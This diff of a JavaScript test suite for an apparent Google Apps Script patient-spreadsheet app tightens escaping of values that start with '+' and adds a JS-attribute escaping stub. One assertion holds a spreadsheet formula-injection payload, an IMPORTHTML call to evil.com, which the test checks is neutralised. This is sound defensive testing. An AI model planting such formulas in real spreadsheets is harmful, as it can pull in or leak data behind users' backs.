@@ -178,7 +178,7 @@ test('Code.gs exige ACCESS_TOKEN em doGet, JSONP e doPost quando ativado e bloqu
     assert.equal(postOk.success, true);
     const pacRows = ss.getSheetByName('Pacientes')._rows;
     assert.equal(pacRows[1][1], "'=IMPORTHTML(\"https://evil.com\",\"table\",1)");
-    assert.equal(pacRows[1][2], '+5516999990000');
+    assert.equal(pacRows[1][2], "'+5516999990000");
 
     // GET com token valido libera os dados
     const getOk = JSON.parse(sandbox.doGet({ parameter: { token: 'sc_segredo_teste_999' } }).getContent());
@@ -589,6 +589,7 @@ test('Code.gs exige ACCESS_TOKEN em doGet, JSONP e doPost quando ativado e bloqu
       isInvalidPatientName: () => false,
       isBlockLabelName: () => false,
       escapeHtml: (s) => String(s || ''),
+      escapeJsAttr: (s) => String(s || '').replace(/\\/g, '\\\\').replace(/'/g, "\\'"),
       Date, String, Number, Boolean, Array, Object, JSON, encodeURIComponent, RegExp
     };
     vm.createContext(notifSandbox);
